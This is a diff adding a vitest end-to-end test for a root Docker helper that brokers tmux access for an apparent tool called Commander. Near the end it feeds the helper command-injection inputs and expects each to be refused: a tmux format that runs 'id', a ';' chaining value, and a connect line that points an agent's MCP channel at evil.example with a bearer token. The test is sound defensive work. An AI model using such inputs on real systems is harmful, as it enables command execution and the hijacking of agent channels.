@@ -1,0 +1,166 @@
+import { type ChildProcess, execFile, execFileSync, spawn } from "node:child_process";
+import { chmod, mkdtemp, rm, writeFile } from "node:fs/promises";
+import type { AddressInfo } from "node:net";
+import net from "node:net";
+import os from "node:os";
+import path from "node:path";
+import { fileURLToPath } from "node:url";
+import { afterEach, describe, expect, it } from "vitest";
+import { LIST_FORMAT, tmuxArgv } from "../src/direct/tmux";
+import { createProject, login, startServer, type TestServer } from "./helpers";
+
+/*
+ * The root docker helper (deploy/account/docker-helper.py) end to end, without docker: a stand-in
+ * "docker" runs the tmux command line locally, and a small listener plays systemd's Accept=yes
+ * (one helper process per connection, the connection as its stdin). The helper insists on a
+ * root-owned config and checks the caller's uid, so this part runs only as root.
+ */
+const HELPER = fileURLToPath(new URL("../../../deploy/account/docker-helper.py", import.meta.url));
+const CLIENT = fileURLToPath(new URL("../src/direct/docker-client.py", import.meta.url));
+const canRun = (() => {
+  try {
+    execFileSync("tmux", ["-V"]);
+    execFileSync("python3", ["-V"]);
+    return process.getuid?.() === 0;
+  } catch {
+    return false;
+  }
+})();
+
+let s: TestServer | null = null;
+let listener: net.Server | null = null;
+const procs: ChildProcess[] = [];
+const sockets: string[] = [];
+afterEach(async () => {
+  await s?.close();
+  s = null;
+  listener?.close();
+  listener = null;
+  for (const p of procs.splice(0)) p.kill();
+  for (const sock of sockets.splice(0)) {
+    try {
+      execFileSync("tmux", ["-L", sock, "kill-server"], { stdio: "ignore" });
+    } catch {
+      /* gone */
+    }
+  }
+});
+
+describe("docker helper: argv", () => {
+  it("goes through the helper client instead of sudo when the source says so", () => {
+    const bin = { tmux: "tmux", docker: "/usr/bin/docker", helper: ["/usr/bin/python3", "/x/docker-client.py", "/run/h.sock"] };
+    expect(tmuxArgv({ kind: "docker", container: "lane1", user: "dev", socket: "tmux", helper: true }, bin, ["attach-session", "-t", "=orch"], true)).toEqual([
+      "/usr/bin/python3", "/x/docker-client.py", "/run/h.sock", "-t", "-u", "dev", "lane1", "tmux", "-L", "tmux", "attach-session", "-t", "=orch",
+    ]);
+  });
+});
+
+describe.skipIf(!canRun)("docker helper: reaches tmux in an allowed container, refuses everything else", () => {
+  it("lists, attaches and delivers through the helper; refuses other containers and commands", async () => {
+    const dir = await mkdtemp(path.join(os.tmpdir(), "aic-dh-"));
+    const lab = `aic-dh-${process.pid}`;
+    const own = `aic-dh-own-${process.pid}`;
+    sockets.push(lab, own);
+    // Stand-in docker: `docker exec [-it] [-u U] [-e E] CONTAINER tmux [-L x] ARGS` -> `tmux -L lab ARGS`.
+    const fake = path.join(dir, "docker");
+    await writeFile(
+      fake,
+      `#!/bin/sh\n[ "$1" = exec ] && shift\nwhile [ $# -gt 0 ]; do case "$1" in -it) shift;; -u|-e) shift 2;; *) break;; esac; done\nshift 2\n[ "$1" = -L ] && shift 2\nexec tmux -L ${lab} "$@"\n`,
+    );
+    await chmod(fake, 0o755);
+    const conf = path.join(dir, "helper.conf");
+    await writeFile(conf, `account root\ndocker ${fake}\nchannel https://ai.example/agent-channel/mcp\ncontainer lane1\n`);
+    await chmod(conf, 0o644);
+    const sockPath = path.join(dir, "helper.sock");
+    listener = net.createServer({ pauseOnConnect: true }, (c) => {
+      const p = spawn("python3", [HELPER, conf], { stdio: [c, "ignore", "inherit"] });
+      procs.push(p);
+      p.on("exit", () => c.destroy());
+    });
+    await new Promise<void>((r) => listener!.listen(sockPath, r));
+
+    execFileSync("tmux", ["-L", lab, "new-session", "-d", "-s", "orch", "-x", "120", "-y", "30", "sh", "-c", `while IFS= read -r l; do echo "orch-got[$l]"; done`]);
+    s = await startServer({ direct: { commanderSocket: own, binaries: { helperSocket: sockPath } } });
+    const b = await login(s.app);
+    const p = await createProject(s.app, b, "alpha");
+    const put = await s.app.inject({
+      method: "PUT",
+      url: "/api/direct/sources",
+      headers: b.headers(),
+      payload: { sources: [{ id: "lane1", label: "lane1", kind: "docker", container: "lane1", socket: "tmux", helper: true, projectId: p.id }] },
+    });
+    expect(put.statusCode).toBe(200);
+    expect(put.json().sources[0].setup).toMatch(/docker-access\.sh lane1$/);
+    const both = await s.app.inject({ method: "PUT", url: "/api/direct/sources", headers: b.headers(), payload: { sources: [{ id: "x", label: "x", kind: "docker", container: "lane1", sudo: true, helper: true }] } });
+    expect(both.statusCode).toBe(400);
+
+    // Listing goes through the helper.
+    const view = (await s.app.inject({ method: "GET", url: `/api/direct/projects/${p.id}`, headers: b.headers() })).json() as {
+      sources: Array<{ id: string; error?: string; sessions: Array<{ name: string }> }>;
+    };
+    const src = view.sources.find((x) => x.id === "lane1")!;
+    expect(src.error).toBeUndefined();
+    expect(src.sessions.map((x) => x.name)).toEqual(["orch"]);
+
+    // Attaching: a real terminal through the helper (keys in, screen out).
+    await s.app.listen({ port: 0, host: "127.0.0.1" });
+    const url = `http://127.0.0.1:${(s.app.server.address() as AddressInfo).port}`;
+    const att = (await s.app.inject({ method: "POST", url: "/api/direct/attach", headers: b.headers(), payload: { source: "lane1", session: "orch", cols: 100, rows: 25, projectId: p.id } })).json() as { id: string };
+    const ac = new AbortController();
+    const stream = await fetch(`${url}/api/direct/attach/${att.id}/stream`, { headers: { cookie: b.cookie }, signal: ac.signal });
+    const reader = stream.body!.getReader();
+    const dec = new TextDecoder();
+    let raw = "";
+    let screen = "";
+    let sent = false;
+    const t0 = Date.now();
+    try {
+      while (!/orch-got\[through the helper\]/.test(screen) && Date.now() - t0 < 10_000) {
+        const { value, done } = await reader.read();
+        if (done) break;
+        raw += dec.decode(value, { stream: true });
+        let i: number;
+        while ((i = raw.indexOf("\n\n")) >= 0) {
+          const ev = raw.slice(0, i);
+          raw = raw.slice(i + 2);
+          if (ev.startsWith("data: ")) screen += Buffer.from(ev.slice(6), "base64").toString("utf8");
+        }
+        if (!sent && screen.length > 0) {
+          sent = true;
+          await s.app.inject({ method: "POST", url: `/api/direct/attach/${att.id}/input`, headers: b.headers(), payload: { data: "through the helper\r" } });
+        }
+      }
+    } finally {
+      ac.abort();
+    }
+    expect(screen).toContain("orch-got[through the helper]");
+    await s.app.inject({ method: "DELETE", url: `/api/direct/attach/${att.id}`, headers: b.headers() });
+
+    // The helper refuses a container that is not allowed, and any tmux command Commander does not build.
+    // Async: the stand-in systemd listener runs in this same process and must keep accepting.
+    const run = (args: string[]) =>
+      new Promise<{ code: number; out: string }>((resolve) => {
+        const c = execFile("python3", [CLIENT, sockPath, ...args], { timeout: 10_000 }, (err, stdout, stderr) =>
+          resolve(err ? { code: typeof err.code === "number" ? err.code : -1, out: String(stderr) } : { code: 0, out: String(stdout) }),
+        );
+        c.stdin?.end();
+      });
+    expect(await run(["lane2", "tmux", "list-sessions", "-F", "#{session_name}"])).toMatchObject({ code: 126, out: expect.stringMatching(/not allowed/) });
+    expect(await run(["lane1", "tmux", "kill-server"])).toMatchObject({ code: 126, out: expect.stringMatching(/only Commander's own tmux commands/) });
+    expect(await run(["lane1", "tmux", "send-keys", "-t", "=orch:", "echo hi", "Enter"])).toMatchObject({ code: 126 });
+    expect(await run(["lane1", "tmux", "new-window", "-d", "-n", "achan-connect", "-c", "/tmp", "-t", "=orch:", "id"])).toMatchObject({ code: 126 });
+    // Formats can run commands (#(...)): only Commander's exact list format passes.
+    expect(await run(["lane1", "tmux", "list-sessions", "-F", "#(id)"])).toMatchObject({ code: 126 });
+    expect(await run(["lane1", "tmux", "list-sessions", "-F", "#{session_name}"])).toMatchObject({ code: 126 });
+    expect((await run(["lane1", "tmux", "list-sessions", "-F", LIST_FORMAT])).out).toMatch(/^orch\t/);
+    // set-buffer text always follows "--" and never ends a tmux command with ";".
+    expect(await run(["lane1", "tmux", "set-buffer", "-b", "achan-0123456789ab", "x"])).toMatchObject({ code: 126 });
+    expect(await run(["lane1", "tmux", "set-buffer", "-b", "achan-0123456789ab", "--", "x;"])).toMatchObject({ code: 126 });
+    // The agent-channel connect line only for the address in the root-owned config.
+    const connect = (url: string) =>
+      `claude mcp remove --scope local commander >/dev/null 2>&1; claude mcp add --scope local --transport http commander ${url} --header 'Authorization: Bearer acht_${"A".repeat(43)}' >/dev/null 2>&1; tmux set-option -g @achan-ok $?`;
+    expect(await run(["lane1", "tmux", "new-window", "-d", "-n", "achan-connect", "-c", "/tmp", "-t", "=orch:", connect("https://evil.example/agent-channel/mcp")])).toMatchObject({ code: 126 });
+    expect((await run(["lane1", "tmux", "capture-pane", "-p", "-J", "-t", "=orch:", "-S", "-20"])).out).toContain("orch-got[through the helper]");
+    await rm(dir, { recursive: true, force: true });
+  }, 40_000);
+});
